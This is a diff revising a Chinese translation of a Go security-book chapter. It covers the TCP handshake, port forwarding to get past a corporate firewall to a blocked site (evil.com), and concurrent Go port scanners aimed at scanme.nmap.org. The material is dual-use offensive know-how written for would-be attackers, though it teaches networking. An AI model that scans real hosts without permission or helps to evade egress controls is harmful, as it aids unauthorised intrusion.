@@ -1,772 +1,832 @@
+# 第2章：TCP、扫描器和代理
+
 ## 摘要
 
-开始使用_传输控制协议(TCP)_ 开发Go的实际应用，TCP是面向连接的可靠通信的主要标准，以及现代网络的基础。TCP无处不在，并且有完善的文档库、代码示例以及易于理解的常用数据包流。必须了解TCP才能全面评估，分析，查询和操作网络。
+让我们从传输控制协议（Transmission Control Protocol，TCP）开始，用 Go 做些实际的应用。TCP 是面向连接的可靠通信的主流标准，也是现代网络的基础。TCP 无处不在，有完善的文档化的库、代码示例，以及通常易于理解的数据包流。要全面地评估、分析、查询和操纵网络流量，你必须理解 TCP。
 
-作为一名黑帽子，应该了解TCP的工作原理，并能够开发可用的TCP组件，以便可以识别开启/关闭的端口，识别潜在地错误的结果，像误报（如，SYN洪流保护）和通过端口转发绕过出口限制等。在本章中，将学习Go中的基本TCP通信。构建并发的，经过适当控制的端口扫描程序；创建可用于端口转发的TCP代理；并重新创建Netcat的“开放安全漏洞”功能。
+作为攻击者，你应该了解 TCP 的工作原理，并能开发出可用的 TCP 组件，以便识别开放/关闭的端口，识别可能出错的结果，例如误报（如 SYN 洪泛防护），以及通过端口转发绕过出口限制。在本章中，你将学习 Go 中基本的 TCP 通信；构建一个并发且限流得当的端口扫描器；创建可用于端口转发的 TCP 代理；并重新实现 Netcat 的“巨大的安全漏洞”功能。
 
-已经有了书籍来讲解TCP的每一个细微的差别，包括数据包的结构和流，可靠性，通信重组等。这种细节超出了本书的范围。更多详细信息请阅读Charles M. Kozierok撰写的《TCP / IP Guide》（No Starch Press，2005）。（注：No Starch Press是一家专注于出版计算机图书的出版社）
+已经有整本整本的书在讲解 TCP 的每一个细微之处，包括数据包的结构和流程、可靠性、通信重组等。这种程度的细节超出了本书的范围。想了解更多细节，请阅读 Charles M. Kozierok 所著的《The TCP/IP Guide》（No Starch Press，2005）。
 
-## 理解TCP握手
+## 理解 TCP 握手
 
-复习回顾一下基本知识。图2-1显示了TCP在查询端口以确定端口是开发，关闭还是过滤时如何使用握手过程。
+对于需要复习的读者，我们来回顾一下基础知识。图 2-1 展示了在查询端口以确定其是开放、关闭还是被过滤时，TCP 如何使用握手过程。
 
-![](https://github.com/YYRise/black-hat-go/raw/dev/ch-2/images/2-1.png#id=gbw7b&originHeight=1000&originWidth=854&originalType=binary&ratio=1&rotation=0&showTitle=false&status=done&style=none&title=)
+![图 2-1](images/2-1.png)
 
-图2-1：TCP握手原理
+*图 2-1：TCP 握手原理*
 
-如果端口是开放的，则会进行3次握手。第一次，客户端发送一个syn数据包，表示通信开始。然后服务端以syn-ack包响应收到的syn包，提示客户端再以ack包响应服务器的确认，至此3次握手结束。然后就可以通信传输数据了。如果端口是关闭的，服务端以rst包代替syn-ack响应。如果流量被防火墙过滤，则客户端通常不会收到服务器的任何响应。
+如果端口是开放的，就会进行三次握手。首先，客户端发送一个 syn 数据包，表示通信开始。然后服务端以 syn-ack 响应，即对收到的 syn 包的确认，提示客户端再以 ack（对服务端响应的确认）收尾。至此就可以传输数据了。如果端口是关闭的，服务端会以 rst 包代替 syn-ack 来响应。如果流量被防火墙过滤，客户端通常不会收到服务端的任何响应。
 
-在做网络开发时，理解这些响应是非常重要的。把输出的数据和这些低级数据包相关联，有助于验证是否已正确建立网络连接并排查潜在的问题。正如本章后面那样，如果客户端-服务器TCP连接未能完成握手，从而导致结果不准确或产生误导，您可以轻松地在代码找出bug。
+在编写网络类工具时，理解这些响应非常重要。把工具的输出和这些底层数据包流关联起来，有助于验证你是否正确建立了网络连接，并排查潜在的问题。正如你在本章后面会看到的，如果你没有让客户端与服务端完成完整的 TCP 握手，就很容易在代码中引入 bug，导致结果不准确或有误导性。
 
 ## 通过端口转发绕过防火墙
 
-通过配置防火墙，可以防止客户端连接到某些服务器的端口，同时允许访问其他服务器的端口。在某些情况下，要规避这些限制，可以使用中间系统代理绕过或穿过防火墙的连接（称为端口转发）。
+可以配置防火墙，阻止客户端连接某些服务器和端口，同时允许访问其他的。在某些情况下，你可以借助中间系统代理连接，绕过或穿过防火墙，从而规避这些限制，这种技术称为端口转发（port forwarding）。
 
-许多企业网络限制内部与恶意站点建立HTTP连接。举例，假如`evil.com`是个恶意网站。如果员工直接浏览`evil.com`，防火墙会阻止该请求。然而，如果员工拥有允许通过防火墙的外部系统（例如，`stacktitan.com`），该员工可以利用允许的域来跳转到`evil.com`。图2-2说明了此概念
+许多企业网络会限制内部资产与恶意站点建立 HTTP 连接。在这个例子中，假设有一个名为 `evil.com` 的恶意网站。如果员工直接浏览 `evil.com`，防火墙会阻止该请求。然而，如果员工拥有一台防火墙允许访问的外部系统（例如 `stacktitan.com`），该员工就可以利用这个被允许的域名，把连接转接到 `evil.com`。图 2-2 说明了这一概念。
 
-![](https://github.com/YYRise/black-hat-go/raw/dev/ch-2/images/2-2.png#id=TueSZ&originHeight=172&originWidth=1000&originalType=binary&ratio=1&rotation=0&showTitle=false&status=done&style=none&title=)
+![图 2-2](images/2-2.png)
 
-图2-2：TCP代理
+*图 2-2：TCP 代理*
 
-客户端通过防火墙连接到目标主机stacktitan.com。该主机配置为将连接转发到`evil.com`主机。尽管防火墙禁止直接连接到`evil.com`，但如此处所示的配置可以使客户端绕过此保护机制并访问`evil.com`。
+客户端穿过防火墙，连接到目标主机 `stacktitan.com`。该主机被配置为把连接转发到主机 `evil.com`。尽管防火墙禁止直接连接 `evil.com`，但如图所示的配置可以让客户端绕过这一保护机制，访问 `evil.com`。
 
-使用端口转发来开发多种限制性网络配置。例如，可以通过跳转框转发流量，以访问分段网络或访问绑定到限制接口的端口。
+你可以利用端口转发突破多种限制性的网络配置。例如，可以通过跳板机（jump box）转发流量，以访问分段的网络，或访问绑定在受限接口上的端口。
 
-## 编写TCP扫描程序
+## 编写 TCP 扫描器
 
-理解TCP端口交互概念的一种有效方法是实现端口扫描程序。顺便理清TCP握手步骤，以及状态改变的影响，这些状态更改可确定TCP端口是否可用，或是否响应关闭或过滤状态。
+理解 TCP 端口交互的一种有效方法是实现一个端口扫描器。通过编写扫描器，你可以观察 TCP 握手中的各个步骤，以及遇到的状态变化所带来的影响，这些变化让你能够判断 TCP 端口是可用的，还是响应为关闭或被过滤状态。
 
-一旦编写完基础的扫描程序，会更快地编写下一个。端口扫描程序可以使用一种连续的方法扫描多个端口；然而，当扫描所有65,535个端口时就会变得很耗时。所以在扫描很多端口时要研究如何使用并发来提高效率。
+写完基础扫描器后，你还会再写一个更快的。端口扫描器可以用单一的连续方式扫描多个端口，但当目标是扫描全部 65,535 个端口时，这会非常耗时。你将探索如何使用并发，让低效的端口扫描器更适合大规模的扫描任务。
 
-还可以将在本节中学习的并发模式应用到本书中及很多其他场景中。
+你还可以把本节学到的并发模式应用到本书的许多其他场景，以及书外的各种场合。
 
 ### 测试端口可用性
 
-创建端口扫描程序的第一步是了解如何初始化从客户端到服务器的连接。整个示例中，将连接并扫描由Nmap的`scanme.nmap.org`服务。为此，要用到 Go 的 net 包中的：`net.Dial(network, address string)`。 第一个参数是一个字符串，用于标识要启动的连接的类型。因为Dial不仅仅适用于TCP；也能创建Unix的sockets，UDP和第4层协议的连接（作者走过这条路，可以说TCP非常好）。可以使用很多字符串，但是为了简洁起见，使用字符串tcp就可以了。
+创建端口扫描器的第一步，是了解如何从客户端向服务器发起连接。在整个示例中，你将连接并扫描 `scanme.nmap.org`，这是 Nmap 项目运行的一项服务。
 
-第二个参数告诉`Dial(network，address string)`要连接的主机。注意，这是单个字符串，而不是字符串和整数。对于IPv4 / TCP连接，采用host：port的形式。例如，scanme.nmap.org:80表示要和scanme.nmap.org的80端口建立TCP连接。
+> **注意**：这是 Nmap 的作者 Fyodor 提供的免费服务，但你在扫描时要有礼貌。他请求：“不要对服务器攻击得太猛。一天扫几次没问题，但不要一天扫 100 次。”
 
-现在知道了如何创建连接，但是如何知道连接是否成功呢？答案是通过判断`Dial(network，address string)`的返回值`Conn` 和`error`，如果连接成功，则`error`为nil。
+为此，你将使用 Go 的 `net` 包中的 `net.Dial(network, address string)`。
 
-尽管有点凑合，但现在已经有了构建单个端口扫描程序所需的所有内容。代码2-1是将其组合起来。
+第一个参数是一个字符串，用于标识要发起的连接类型。这是因为 `Dial` 不仅适用于 TCP，也能创建使用 Unix socket、UDP 以及只存在于你脑子里的第 4 层协议的连接（作者们走过这条路，只能说 TCP 非常好用）。可以提供的字符串有很多，但为简洁起见，这里使用字符串 `tcp`。
 
-```go
-package main
-import (
-    "fmt"
-    "net"
-)
-func main() {
-    _, err := net.Dial("tcp", "scanme.nmap.org:80")
-    if err == nil {
-        fmt.Println("Connection successful")
-    }
-}
-```
+第二个参数告诉 `Dial(network, address string)` 要连接的主机。注意，这是单个字符串，而不是字符串加整数。对于 IPv4/TCP 连接，该字符串的形式为 `host:port`。例如，要连接 `scanme.nmap.org` 的 TCP 80 端口，就提供 `scanme.nmap.org:80`。
 
-代码 2-1: 只扫描一个端口的基础扫描程序 ([https://github.com/blackhat-go/bhg/blob/master/ch-2/dial/main.go/](https://github.com/blackhat-go/bhg/blob/master/ch-2/dial/main.go/))
+现在你知道了如何创建连接，但如何知道连接是否成功呢？答案是通过错误检查：`Dial(network, address string)` 返回 `Conn` 和 `error`，如果连接成功，`error` 为 `nil`。因此，要验证连接，只需检查 `error` 是否等于 `nil`。
 
-运行此代码。如果访问到很多信息，则表示连接成功。
-
-### 非并发的扫描
-
-一次扫描一个端口没什么用，效率也肯定不高。 TCP端口范围是1到65535；为了测试，只扫描端口1至1024。使用for循环实现：
-
-```go
-for i:=1; i <= 1024; i++ {
-}
-```
-
-现在有了一个整数，但是需要一个字符串作为`Dial(network, address string)`的第二个参数。至少有两种方法可以将整数转换为字符串。一种方法是使用字符串转换包strconv。另一种方法是使用fmt包中的`Sprintf(format string，... interface {})`，返回格式化的字符串。
+至此，你已经具备构建单端口扫描器所需的全部要素，尽管这个扫描器不太礼貌。清单 2-1 展示了如何把它们组合起来。（所有以 `/` 为根路径的代码清单，都位于所提供的 GitHub 仓库 https://github.com/blackhat-go/bhg/ 下。）
 
 ```go
 package main
+
 import (
-    "fmt"
+	"fmt"
+	"net"
 )
+
 func main() {
-    for i := 1; i <= 1024; i++ {
-        address := fmt.Sprintf("scanme.nmap.org:%d", i)
-        fmt.Println(address)
-    }
+	_, err := net.Dial("tcp", "scanme.nmap.org:80")
+	if err == nil {
+		fmt.Println("Connection successful")
+	}
 }
 ```
 
-代码 2-2: 扫描scanme.nmap.org的1024个端口([https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-slow/main.go/](https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-slow/main.go/))
+*清单 2-1：只扫描一个端口的基础端口扫描器（[/ch-2/dial/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/dial/main.go)）*
 
-剩下的就是将示例中的地址传入`Dial(network, address string)`，并执行上一部分中相同的错误检查来测试端口的可用性。如果连接成功，还应该添加些逻辑来关闭连接；这样连接就不会一直打开。调用Conn的Close()函数结束连接会优雅些。代码清单2-3是完整的端口扫描程序。
+运行这段代码。只要你能访问互联网，就应该看到 `Connection successful`。
+
+### 非并发扫描
+
+一次只扫描一个端口没什么用，效率也肯定不高。TCP 端口范围是 1 到 65535；但为了测试，我们只扫描 1 到 1024 号端口。为此可以使用 `for` 循环：
+
+```go
+for i := 1; i <= 1024; i++ {
+}
+```
+
+现在你有了一个 `int`，但别忘了，`Dial(network, address string)` 的第二个参数需要的是字符串。至少有两种方法可以把整数转换为字符串。一种是使用字符串转换包 `strconv`。另一种是使用 `fmt` 包中的 `Sprintf(format string, a ...interface{})`，它（和 C 语言中的同类函数相似）返回由格式字符串生成的字符串。
+
+用清单 2-2 的代码创建一个新文件，确保循环和字符串生成都能正常工作。运行这段代码应该会打印 1024 行，但不必特意去数。
 
 ```go
 package main
+
 import (
-    "fmt"
-    "net"
+	"fmt"
 )
+
 func main() {
-    for i := 1; i <= 1024; i++ {
-        address := fmt.Sprintf("scanme.nmap.org:%d", i)
-        conn, err := net.Dial("tcp", address)
-        if err != nil {
-            // port is closed or filtered.
-continue }
-        conn.Close()
-        fmt.Printf("%d open\n", i)
-} }
+	for i := 1; i <= 1024; i++ {
+		address := fmt.Sprintf("scanme.nmap.org:%d", i)
+		fmt.Println(address)
+	}
+}
 ```
 
-代码 2-3: 完整的端口扫描程序 ([https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-slow/main.go/](https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-slow/main.go/))
+*清单 2-2：扫描 scanme.nmap.org 的 1024 个端口（[/ch-2/tcp-scanner-slow/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/tcp-scanner-slow/main.go)）*
 
-编译并执行此代码对目标轻量扫描，应该会有几个打开的端口。
+剩下的就是把上面示例中的 `address` 变量传入 `Dial(network, address string)`，并执行与上一节相同的错误检查来测试端口可用性。你还应该添加一些逻辑，在连接成功时关闭连接，这样连接就不会一直开着。善始善终地结束（FIN）连接才是有礼貌的做法（译注：FIN 是 TCP 用于结束连接的标志，这里一语双关）。为此，需要对 `Conn` 调用 `Close()`。清单 2-3 展示了完整的端口扫描器。
+
+```go
+package main
+
+import (
+	"fmt"
+	"net"
+)
+
+func main() {
+	for i := 1; i <= 1024; i++ {
+		address := fmt.Sprintf("scanme.nmap.org:%d", i)
+		conn, err := net.Dial("tcp", address)
+		if err != nil {
+			// port is closed or filtered.
+			continue
+		}
+		conn.Close()
+		fmt.Printf("%d open\n", i)
+	}
+}
+```
+
+*清单 2-3：完整的端口扫描器（[/ch-2/tcp-scanner-slow/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/tcp-scanner-slow/main.go)）*
+
+编译并执行这段代码，对目标进行一次轻量扫描。你应该会看到几个开放的端口。
 
 ### 并发扫描
 
-上一个扫描程序一次扫描多个端口，但是并发扫描会更快些。为此，引入goroutine，只要系统能处理过来，可用内存足够，Go就可以创建尽可能多的goroutine。
+上一个扫描器是在单次运行中依次扫描多个端口（原文用 in a single go 玩了个双关）。而你现在的目标是并发地扫描多个端口，这会让端口扫描器更快。为此，你将利用 goroutine 的威力。Go 允许你创建系统所能承受的任意多个 goroutine，仅受可用内存的限制。
 
-#### “更快的”扫描器版本
+#### “太快”的扫描器版本
 
-并发扫描的最本质的做法是将`Dial(network, address string)`封装在一个goroutine中去调用。因此，将代码2-4保存到新文件scan-too-fast.go，然后执行该文件。
+创建并发运行的端口扫描器，最朴素的做法是把对 `Dial(network, address string)` 的调用包在一个 goroutine 里。为了从自然后果中学习，请把清单 2-4 的代码保存为新文件 `scan-too-fast.go` 并执行。
 
 ```go
 package main
+
 import (
-    "fmt"
-    "net"
+	"fmt"
+	"net"
 )
+
 func main() {
-    for i := 1; i <= 1024; i++ {
-        go func(j int) {
-            address := fmt.Sprintf("scanme.nmap.org:%d", j)
-            conn, err := net.Dial("tcp", address)
-            if err != nil {
-                return
-            }
-            conn.Close()
-            fmt.Printf("%d open\n", j)
-        }(i)
-    }
+	for i := 1; i <= 1024; i++ {
+		go func(j int) {
+			address := fmt.Sprintf("scanme.nmap.org:%d", j)
+			conn, err := net.Dial("tcp", address)
+			if err != nil {
+				return
+			}
+			conn.Close()
+			fmt.Printf("%d open\n", j)
+		}(i)
+	}
 }
 ```
 
-Listing 2-4: 更快的扫描代码 ([https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-too-fast/main.go/](https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-too-fast/main.go/))
+*清单 2-4：速度过快的扫描器（[/ch-2/tcp-scanner-too-fast/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/tcp-scanner-too-fast/main.go)）*
 
-运行此代码后，程序应该立即退出：
+运行这段代码后，你应该会观察到程序几乎立即退出：
 
 ```bash
 $ time ./tcp-scanner-too-fast
-./tcp-scanner-too-fast 0.00s user 0.00s system 90% cpu 0.004 total
+./tcp-scanner-too-fast  0.00s user 0.00s system 90% cpu 0.004 total
 ```
 
-这是因为为每一个连接分配了一个goroutine，main函数所在的goroutine并不知道要等待连接。因此，代码执行完for循环后就退出了，这要比代码里的网络通信快多了。也就无法得到正确的结果了。
+你刚运行的代码为每个连接启动了一个 goroutine，而 main goroutine 并不知道要等待连接完成。因此，`for` 循环一结束，代码就完成并退出了，这可能比代码与目标端口之间的网络数据包交换还要快。对于数据包仍在传输途中的端口，你可能得不到准确的结果。
 
-有几种方法可以修正。一种是使用sync包的`WaitGroup`，用来控制并发线程安全。`WaitGroup`是结构体类型，可以用下面方式创建：
+有几种方法可以修正。一种是使用 `sync` 包中的 `WaitGroup`，它是一种线程安全地控制并发的方式。`WaitGroup` 是结构体类型，可以像下面这样创建：
 
 ```go
 var wg sync.WaitGroup
 ```
 
-创建`WaitGroup`后就可以调用它的几种方法了。第一个是`Add(int)`，将参数值加到内部的计数器值上。下一个是`Done()`，将计数器值减一。最后是`Wait()`，阻塞所调用的goroutine，直到内部计数器值变为0。组合这几个函数的调用就能让main goroutine等待所有的goroutine执行完。
+创建 `WaitGroup` 之后，就可以调用这个结构体的几个方法了。第一个是 `Add(int)`，它把内部计数器增加所传入的数值。接下来是 `Done()`，它把计数器减一。最后是 `Wait()`，它会阻塞调用它的 goroutine，在内部计数器归零之前不允许继续执行。组合这几个调用，就能确保 main goroutine 等待所有连接完成。
 
-#### 使用`WaitGroup`同步扫描
+#### 使用 `WaitGroup` 的同步扫描
 
-代码2-5使用goroutines实现的端口扫描程序。
+清单 2-5 展示了同样的端口扫描程序，只是 goroutine 的实现方式不同。
 
 ```go
 package main
+
 import (
-    "fmt"
-    "net"
-"sync"
+	"fmt"
+	"net"
+	"sync"
 )
+
 func main() {
-  ❶ var wg sync.WaitGroup
-    for i := 1; i <= 1024; i++ {
-      ❷ wg.Add(1)
-        go func(j int) {
-          ❸ defer wg.Done()
-            address := fmt.Sprintf("scanme.nmap.org:%d", j) 
-            conn, err := net.Dial("tcp", address)
-            if err != nil {
-                return 
-            }
-            conn.Close()
-            fmt.Printf("%d open\n", j)
-        }(i)
-    }
-  ❹ wg.Wait() 
+	❶ var wg sync.WaitGroup
+	for i := 1; i <= 1024; i++ {
+		❷ wg.Add(1)
+		go func(j int) {
+			❸ defer wg.Done()
+			address := fmt.Sprintf("scanme.nmap.org:%d", j)
+			conn, err := net.Dial("tcp", address)
+			if err != nil {
+				return
+			}
+			conn.Close()
+			fmt.Printf("%d open\n", j)
+		}(i)
+	}
+	❹ wg.Wait()
 }
 ```
 
-代码 2-5: 使用`WaitGroup`的同步扫描器 ([https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-wg-too-fast/main.go/](https://github.com/blackhat-go/bhg/ch-2/tcp-scanner-wg-too-fast/main.go/))
+*清单 2-5：使用 `WaitGroup` 的同步扫描器（[/ch-2/tcp-scanner-wg-too-fast/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/tcp-scanner-wg-too-fast/main.go)）*
 
-代码逻辑与初始版本大致相同。在此版本的程序中，创建了用作同步计数的`sync.WaitGroup`❶，每次创建扫描端口的goroutine时，通过`wg.Add(1)`递增计数器的值❷，并且defer语句调用`wg.Done()`，每当执行完后就使计数器的值递减❸。`main()`函数调用`wg.Wait()`，等待所有的goroutine执行完，且计数器的值归0❹。
+这一版代码与最初的版本基本相同，不同之处是增加了显式跟踪剩余工作量的代码。在这个版本中，你创建了用作同步计数器的 `sync.WaitGroup` ❶，每次创建 goroutine 去扫描端口时，通过 `wg.Add(1)` 递增计数器 ❷，并用 defer 语句调用 `wg.Done()`，每完成一个工作单元就把计数器递减 ❸。`main()` 函数调用 `wg.Wait()`，它会一直阻塞，直到所有工作完成、计数器回到零 ❹。
 
-该程序的版本更好，但仍然不正确。如果多次运行或在不同机器执行可能得到不一致的结果。同时扫描过多的主机或端口可能会导致网络或系统限制，造成结果不正确。继续，在代码中将1024更改为65535，并且将服务器地址改为本机的127.0.0.1。如果需要，可以使用Wireshark或tcpdump查看打开这些连接的速度。
+这个版本的程序更好，但仍然不正确。如果你针对多个主机多次运行，可能会看到不一致的结果。同时扫描过多的主机或端口，可能导致网络或系统的限制扭曲你的结果。请继续，把代码中的 1024 改成 65535，并把目标服务器改为本机 127.0.0.1。如果愿意，你可以用 Wireshark 或 tcpdump 查看这些连接被打开的速度有多快。
 
 #### 使用工作池的端口扫描
 
-为避免不一致，使用goroutine池来管理并发的执行。使用for循环创建一定数量goroutines作为资源池。然后，在`main()`所在的“线程”中使用channel来提供任务。
+为避免结果不一致，你将使用 goroutine 池来管理并发执行的工作。你会用 `for` 循环创建一定数量的 worker goroutine 作为资源池。然后，在 `main()` 所在的“线程”中，使用通道来提供工作。
 
-首先，创建有100个工人，int类型channel的新程序，并输出到屏幕上。仍然使用`WaitGroup`阻塞执行。在main中调用初始化的代码。基于此的函数如2-6所示：
+首先，创建一个新程序，它有 100 个 worker，消费一个 `int` 类型的通道，并把收到的数字打印到屏幕上。你仍然使用 `WaitGroup` 来阻塞执行。先写好 main 函数的初始代码框架，然后在它上方写出清单 2-6 所示的函数。
 
 ```go
 func worker(ports chan int, wg *sync.WaitGroup) {
-    for p := range ports {
-        fmt.Println(p)
-    wg.Done() }
+	for p := range ports {
+		fmt.Println(p)
+		wg.Done()
+	}
 }
 ```
 
-代码 2-6: 处理任务工作代码
+*清单 2-6：处理工作的 worker 函数*
 
-`worker(chan int, *sync.WaitGroup)`需要两个参数：int类型的channel和WaitGroup指针。channel用来接收工作，WaitGroup用于标记工作完成。
+`worker(int, *sync.WaitGroup)` 函数接收两个参数：一个 `int` 类型的通道和一个指向 `WaitGroup` 的指针。通道用来接收工作，`WaitGroup` 用来跟踪单个工作项何时完成。
 
-现在，添加清单2-7中所示的main()函数，该函数管理任务量并将任务提供给`worker(chan int, *sync.WaitGroup)`。
+现在，添加清单 2-7 所示的 `main()` 函数，它负责管理工作量，并把工作提供给 `worker(int, *sync.WaitGroup)` 函数。
 
 ```go
 package main
+
 import (
-    "fmt"
-    "sync" 
+	"fmt"
+	"sync"
 )
+
 func worker(ports chan int, wg *sync.WaitGroup) {
-  ❶ for p := range ports {
-        fmt.Println(p)
-        wg.Done() 
-    }
+	❶ for p := range ports {
+		fmt.Println(p)
+		wg.Done()
+	}
 }
+
 func main() {
-  ❷ ports := make(chan int, 100) 
-    var wg sync.WaitGroup
-  ❸ for i := 0; i < cap(ports); i++ { 
-        go worker(ports, &wg)
-    }
-    for i := 1; i <= 1024; i++ {
-        wg.Add(1) 
-      ❹ ports <- i
-    }
-    wg.Wait()
-  ❺ close(ports)
+	❷ ports := make(chan int, 100)
+	var wg sync.WaitGroup
+	❸ for i := 0; i < cap(ports); i++ {
+		go worker(ports, &wg)
+	}
+	for i := 1; i <= 1024; i++ {
+		wg.Add(1)
+		❹ ports <- i
+	}
+	wg.Wait()
+	❺ close(ports)
 }
 ```
 
-代码 2-7: 基本的工作池 ([https://github.com/blackhat-go/ch-3/tcp-sync-scanner/main.go/](https://github.com/blackhat-go/ch-3/tcp-sync-scanner/main.go/))
+*清单 2-7：基本的工作池（[/ch-2/tcp-sync-scanner/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/tcp-sync-scanner/main.go)）*
 
-首先，使用`make()`❷创建channel，第二个参数100是设置channel的缓存大小，缓存的意思是不需要等待消费掉channel里的值就能往channel里写入。带有缓存的channel是处理多个消费者和生产者的理想产物。此处，channel的容量设为100，即生成者发送100个值后才会阻塞。这能稍微提高点性能，因为所有任务可以立即执行。
+首先，使用 `make()` ❷ 创建通道。这里给 `make()` 传入了第二个参数，即 `int` 值 100。这让通道成为带缓冲的，意味着你可以在无需等待接收方读取的情况下向它发送数据。带缓冲的通道非常适合维护和跟踪多个生产者与消费者的工作。你把通道容量限定为 100，也就是说，发送方在通道容纳了 100 个数据项之后才会阻塞。这会略微提升性能，因为所有 worker 可以立即启动。
 
-接下来，使用for循环❸启动所需的worker数量——在本例中为100。在`worker(int, *sync.WaitGroup)`函数中使用range❶持续地从ports管道消费数据，直到关闭channel才退出循环。目前为止还没有任务要处理，但接下来就有了。在`main()`函数中依次遍历端口，将端口通过ports管道❹发送给worker。所有的任务完成后就可以关闭管道了❺。
+接下来，使用 `for` 循环 ❸ 启动所需数量的 worker，本例中是 100 个。在 `worker(int, *sync.WaitGroup)` 函数中，使用 `range` ❶ 持续地从 `ports` 通道接收数据，循环直到通道被关闭。注意，worker 目前还没有做任何实际工作，这很快就会补上。在 `main()` 函数中按顺序遍历端口，通过 `ports` 通道 ❹ 把端口发送给 worker。所有工作完成后，关闭通道 ❺。
 
-编译并允许该程序会在屏幕上看到输出的端口。有趣的是：这些端口的输出是无序的。欢迎来到精彩的并行世界。
+构建并执行这个程序后，你会看到数字被打印到屏幕上。你可能会注意到一个有趣的现象：这些数字的打印没有特定顺序。欢迎来到精彩的并行世界。
 
-#### 多管道通讯
+#### 多通道通信
 
-插入到本节前面的代码中就完成了端口扫描器，且可以正常的工作。然而，因为该扫描器不会按顺序检查端口，所以打印的端口是无序的。重构下看起来更优雅些，重构后逻辑仍然一样，应该不会有问题。重构的另一个好处是完全删除了`WaitGroup`的依赖，因为会有其他的方法跟踪groutine的完成情况。例如，如果扫描1024个端口就好像worker的管道中发送1024次，并且也将结果发送到main线程1024次。因为发送的任务数量要和收到的结果数量相同，因此程序就能知道何时关闭管道并随后关闭worker。
+要完成端口扫描器，你可以把本节前面的代码接入进来，它能正常工作。然而，因为扫描器不会按顺序检查端口，所以打印出来的端口是无序的。要解决这个问题，你需要用单独的线程把端口扫描的结果传回主线程，在打印之前对端口排序。这一修改的另一个好处是，你可以完全去掉对 `WaitGroup` 的依赖，因为你有了另一种跟踪完成情况的方法。例如，如果你扫描 1024 个端口，就要向 worker 通道发送 1024 次，同时需要把这些工作的结果 1024 次发回主线程。因为发送的工作单元数量与收到的结果数量相同，所以程序能够知道何时关闭通道，并随后关闭 worker。
 
-代码2-8是修改后的代码，完整的端口扫描程序。
+清单 2-8 演示了这一修改，它完成了端口扫描器。
 
 ```go
 package main
+
 import (
-    "fmt"
-    "net"
-    "sort"
+	"fmt"
+	"net"
+	"sort"
 )
-func worker(ports, results chan int) { 
-    for p := range ports {
-        address := fmt.Sprintf("scanme.nmap.org:%d", p)
-        conn, err := net.Dial("tcp", address)
-        if err != nil {
-            results <- 0 
-            continue
-        }
-        conn.Close() 
-        results <- p
-    } 
+
+❶ func worker(ports, results chan int) {
+	for p := range ports {
+		address := fmt.Sprintf("scanme.nmap.org:%d", p)
+		conn, err := net.Dial("tcp", address)
+		if err != nil {
+			❷ results <- 0
+			continue
+		}
+		conn.Close()
+		❸ results <- p
+	}
 }
+
 func main() {
-    ports := make(chan int, 100)
-    results := make(chan int) 
-    var openports []int
-    for i := 0; i < cap(ports); i++ {
-        go worker(ports, results)
-    }
-    go func() {
-        for i := 1; i <= 1024; i++ {
-            ports <- i 
-        }
-    }()
-    for i := 0; i < 1024; i++ { 
-        port := <-results
-        if port != 0 {
-            openports = append(openports, port)
-        } 
-    }
-    close(ports)
-    close(results)
-    sort.Ints(openports)
-    for _, port := range openports {
-        fmt.Printf("%d open\n", port)
-    }
+	ports := make(chan int, 100)
+	❹ results := make(chan int)
+	❺ var openports []int
+
+	for i := 0; i < cap(ports); i++ {
+		go worker(ports, results)
+	}
+
+	❻ go func() {
+		for i := 1; i <= 1024; i++ {
+			ports <- i
+		}
+	}()
+
+	❼ for i := 0; i < 1024; i++ {
+		port := <-results
+		if port != 0 {
+			openports = append(openports, port)
+		}
+	}
+
+	close(ports)
+	close(results)
+	❽ sort.Ints(openports)
+	for _, port := range openports {
+		fmt.Printf("%d open\n", port)
+	}
 }
 ```
 
-代码 2-8: 使用多管道扫描端口([https://github.com/blackhat-go/bhg](https://github.com/blackhat-go/bhg) /ch-2/tcp-scanner-final/main.go/)
+*清单 2-8：使用多个通道的端口扫描（[/ch-2/tcp-scanner-final/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/tcp-scanner-final/main.go)）*
 
-`worker(ports, results chan int)`函数修改为接收两个管道；其余的逻辑一样，端口关闭发送0值，端口开启就发送该端口值。此外，还创建了一个将结果返回到main线程的管道。为方便排序，使用切片保存结果。接下来，单起一个goroutine发送任务，因为必须先启动接收结果的循环，然后才能继续执行100多个任务。
+`worker(ports, results chan int)` 函数被修改为接收两个通道 ❶；其余逻辑基本相同，只是如果端口关闭，就发送 0 ❷，如果端口开放，就发送该端口号 ❸。此外，你还创建了一个单独的通道，用来把结果从 worker 传回主线程 ❹。然后用切片 ❺ 存放结果，以便之后排序。接下来，需要在单独的 goroutine 中向 worker 发送端口 ❻，因为结果收集循环必须先启动，超过 100 个的工作才能继续下发。
 
-接收结果的循环从管道中接收1024次结果。将不为0的端口添加到切片中。之后关闭管道，使用`sort`函数排序切片中开放的端口。剩下的就是循环切片，并将开放的端口打印到屏幕上。
+结果收集循环 ❼ 从 `results` 通道接收 1024 次。如果端口不等于 0，就把它追加到切片中。关闭通道之后，使用 `sort` ❽ 对开放端口的切片排序。剩下的就是遍历切片，把开放的端口打印到屏幕上。
 
-现在有了一个高效的端口扫描器。花点时间看下代码，尤其是worker的数量。数量越多，程序应执行得越快。但是，过多的worker会让结果不稳定。当编写供其他人使用的工具时，希望合适的默认值达到可靠的速度，但是，还应允许用户选择worker数量。
+这样就得到了一个高效的端口扫描器。花点时间摆弄一下这段代码，特别是 worker 的数量。数量越多，程序执行应该越快。但如果 worker 加得太多，结果就可能变得不可靠。当你编写供他人使用的工具时，应该选用一个以可靠性优先于速度的合理默认值。不过，你也应该允许用户通过选项自行指定 worker 的数量。
 
